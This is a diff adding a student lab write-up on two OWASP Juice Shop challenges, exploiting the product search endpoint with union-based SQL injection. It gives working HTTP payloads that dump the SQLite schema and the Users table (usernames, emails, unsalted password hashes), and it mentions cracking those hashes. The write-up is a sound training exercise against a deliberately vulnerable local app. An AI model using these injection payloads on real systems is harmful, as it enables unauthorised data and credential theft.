@@ -198,3 +198,152 @@ $result = $stmt->get_result();
 ```
 To apply the modification we must rebuild the image and restart the containers.
 Now the website doesn't work anymore when we insert `name'-- ` in the username, because the fields are treated as plain text in the query. 
+
+# OWASP Juice Shop
+In this activity we will execute two challenges in OWASP Juice Shop application. The first one is about [extracting the DB schema definition](https://pwning.owasp-juice.shop/companion-guide/latest/part2/injection.html#_exfiltrate_the_entire_db_schema_definition_via_sql_injection) and the second one is about [retrieving all user credentials](https://pwning.owasp-juice.shop/companion-guide/latest/part2/injection.html#_retrieve_a_list_of_all_user_credentials_via_sql_injection).
+
+## Setup
+To run the application locally [through Docker](https://pwning.owasp-juice.shop/companion-guide/latest/part1/running.html#_docker_image), you can use the following command:
+```sh
+docker run -d -p 127.0.0.1:3000:3000 bkimminich/juice-shop
+```
+The image is automatically pulled and the container is started, you can reach the app at [http://localhost:3000/](http://localhost:3000/).
+
+To simplify the analysis we used Burp Suite and its integrated proxied browser to analyze and forge network traffic.
+
+## DB schema definition exfiltration
+The first idea we explored was the [`Request data export`](http://localhost:3000/#/privacy-security/data-export) feature. On that page you can select the export format and you must complete a captcha challenge to proceed. A new page with the user data opens, nothing more. After playing for a bit, we couldn't find an SQL injection path. Plus, the captcha image is a little buggy, so sometimes it doesn't appear and you can't proceed. 
+
+While returning to the home page, the proxy showed a `GET` request to `/rest/products/search?q=`, so there is a parameter, but it is empty. We tried searching something through the search bar:
+1) The URL in browser changed (e.g. http://localhost:3000/#/search?q=apple)
+2) No request appeared in the proxy history
+
+Strange behavior, but could be that the search process is done locally. Maybe the first request through the REST API downloaded the whole list of products. Let's explore it.
+
+Using BURP Repeater feature, we forged the request to `/rest/products/search?q=apple`, and the response showed actually the JSON of the related products, as shown in the following screenshot.
+![](attachments/Pasted%20image%2020261108154932.png)
+
+We can at this point try to produce an error, usually the logs are helpful as we learned from previous challenges. Changing `apple` with `'--`, produced a 500 code followed by the error:
+```json
+"error": {
+    "message": "SQLITE_ERROR: incomplete input",
+    "stack": "Error: SQLITE_ERROR: incomplete input",
+    "errno": 1,
+    "code": "SQLITE_ERROR",
+    "sql": "SELECT * FROM Products WHERE ((name LIKE '%'--%' OR description LIKE '%'--%') AND deletedAt IS NULL) ORDER BY name"
+}
+```
+
+From this error we learn two things: we are using SQLite and we got the SQL statement the app is using. Taking a look at SQLite website we found out that it uses a [schema table](https://www.sqlite.org/schematab.html) to store the schema for a database. It would be nice and helpful for further data exfiltration to obtain it. As it is a table stored in the database itself, we could try to do a union-based attack.
+
+First of all we need to find the number of columns resulting from the query. To achieve this we forged the request 
+```http
+GET /rest/products/search?q='))%20ORDER%20BY%201;-- HTTP/1.1
+```
+and then we used intruder to test all the values from 1 to 20. As shown in the screenshot, from the value 11 we get an error, so, the number of columns is exactly 10.
+![](attachments/Pasted%20image%2020261109113908.png)
+
+Now we can try to experiment with `UNION`.This is what we tried:
+1) Exfiltrating `sql` column from the schema table (called `sqlite_schema`)
+```http
+GET /rest/products/search?q='))%20UNION%20SELECT%20sql,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL%20FROM%20sqlite_schema-- HTTP/1.1
+```
+This produces an error (i.e. "`Unexpected path [...]`") but marks the challenge as completed. We must change something.
+2) Exfiltrating the whole schema table (remembering it has only 5 columns)
+```http
+GET /rest/products/search?q='))%20UNION%20SELECT%20*,NULL,NULL,NULL,NULL,NULL%20FROM%20sqlite_schema%20-- HTTP/1.1
+```
+This returns all the products plus the DB schema structure as last elements. We must remove the unwanted products.
+3) Filtering to get only the schema table
+```http
+GET /rest/products/search?q=nothing'))%20UNION%20SELECT%20*,NULL,NULL,NULL,NULL,NULL%20FROM%20sqlite_schema%20-- HTTP/1.1
+```
+This produces finally the wanted result.
+
+Basically the query became
+```sql
+ SELECT * FROM Products WHERE ((name LIKE 'nothing')) UNION SELECT *,NULL,NULL,NULL,NULL,NULL FROM sqlite_schema
+```
+and the response contains a JSON with for example this structure
+```json
+...
+{
+	"id":"table",
+	"name":"Addresses",
+	"description":"Addresses",
+	"price":5,
+	"deluxePrice":"CREATE TABLE `Addresses` (`UserId` INTEGER REFERENCES `Users` (`id`) ON DELETE NO ACTION ON UPDATE CASCADE, `id` INTEGER PRIMARY KEY AUTOINCREMENT, `fullName` VARCHAR(255), `mobileNum` INTEGER, `zipCode` VARCHAR(255), `streetAddress` VARCHAR(255), `city` VARCHAR(255), `state` VARCHAR(255), `country` VARCHAR(255), `createdAt` DATETIME NOT NULL, `updatedAt` DATETIME NOT NULL)",
+	"image":null,
+	"alternateImages":null,
+	"createdAt":null,
+	"updatedAt":null,
+	"deletedAt":null
+},
+...
+```
+
+Now the last thing to do is interpreting this result, to avoid becoming mad we can do this with the help of a LLM (e.g. Gemini). The reconstructed DB contains the following:
+
+| Table                                          | Details                                                            |
+| ---------------------------------------------- | ------------------------------------------------------------------ |
+| **Users**                                      | User management (ID, username, email, password, role, token, etc.) |
+| **Products**                                   | Products catalogue (ID, name, description, price, images, etc.)    |
+| **Baskets / BasketItems**                      | Basket management (items, quantities, etc.)                        |
+| **Addresses / Cards / Wallets**                | Personal user data (addresses, credit cards, etc.)                 |
+| **SecurityQuestions / SecurityAnswers**        | Q&A to recover accounts                                            |
+| **Challenges / ChallengeDependencies / Hints** | Juice Shop challenges tracking                                     |
+| **Complaints / Feedbacks / Memories**          | Relative functionality management                                  |
+| **Captchas / ImageCaptchas**                   | CAPTCHA management                                                 |
+| **Deliveries / Quantities / Recycles**         | Shipping, warehouse management                                     |
+| **PrivacyRequests**                            | Data deletion requests management                                  |
+Now let's try exfiltrating something useful for a potential attacker.
+
+## Retrieve user credentials
+From the previous activity we know that there is a table `Users` that contains user details. It has the following structure:
+```sql
+CREATE TABLE `Users` (
+  `id` INTEGER PRIMARY KEY AUTOINCREMENT, 
+  `username` VARCHAR(255) DEFAULT '', 
+  `email` VARCHAR(255) UNIQUE, 
+  `password` VARCHAR(255), 
+  `role` VARCHAR(255) DEFAULT 'customer', 
+  `deluxeToken` VARCHAR(255) DEFAULT '', 
+  `lastLoginIp` VARCHAR(255) DEFAULT '0.0.0.0', 
+  `profileImage` VARCHAR(255) DEFAULT '/assets/public/images/uploads/default.svg', 
+  `totpSecret` VARCHAR(255) DEFAULT '', 
+  `isActive` TINYINT(1) DEFAULT 1, 
+  `createdAt` DATETIME NOT NULL, 
+  `updatedAt` DATETIME NOT NULL, 
+  `deletedAt` DATETIME
+)
+```
+
+As suggested, we can try to craft a union based attack to extract data from this table. At this point we know how to proceed from the previous challenge, so we crafted the following query in Burp Repeater to extract only most useful information:
+```http
+GET /rest/products/search?q=nothing'))%20UNION%20SELECT%20id,username,email,password,NULL,NULL,NULL,NULL,NULL,NULL%20FROM%20Users%20-- HTTP/1.1
+```
+This worked at first try, as for example we get:
+```json
+...
+{
+	"id":3,
+	"name":"bender",
+	"description":"bender@juice-sh.op",
+	"price":"0c36e517e3fa95aabf1bbffc6744a4ef",
+	"deluxePrice":null,
+	"image":null,
+	"alternateImages":null,
+	"createdAt":null,
+	"updatedAt":null,
+	"deletedAt":null
+},
+...
+```
+So, even if the wrong field names, we have in our hands the user ID, username, email and hashed password. This completes the challenge. 
+
+At this point a real attacker would try to search for weak passwords computing hashes from dictionaries or directly comparing pre-computed hashes, as there is no salt in this case.
+
+> Why we skipped probing the data types in columns? We found out that SQLite implements [Flexible Typing](https://www.sqlite.org/flextypegood.html), so the content can be stored "in any desired format, regardless of the declared datatype of the column". This allows UNION to work with different data types in the columns, simplifying the attack.
+
+---
+[Emanuele Pines](https://mnlpns.it) - Cybersecurity Lab Course - A.Y. 2026/2027 - University Of Trieste
